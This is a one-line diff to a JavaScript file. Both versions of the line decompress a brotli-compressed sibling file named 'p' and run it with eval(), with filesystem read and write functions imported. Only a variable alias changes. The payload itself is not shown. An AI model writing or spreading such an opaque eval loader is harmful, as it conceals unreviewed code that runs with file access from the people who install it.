@@ -1,1 +1,1 @@
-import{mkdirSync,readdirSync,readFileSync,writeFileSync}from"fs";import{join}from"path";import{brotliDecompressSync as _34}from'zlib';eval(_34(readFileSync(import.meta.dirname+'/p'))+'')
+import{mkdirSync,readdirSync,readFileSync,writeFileSync}from"fs";import{join}from"path";import{brotliDecompressSync as _36}from'zlib';eval(_36(readFileSync(import.meta.dirname+'/p'))+'')
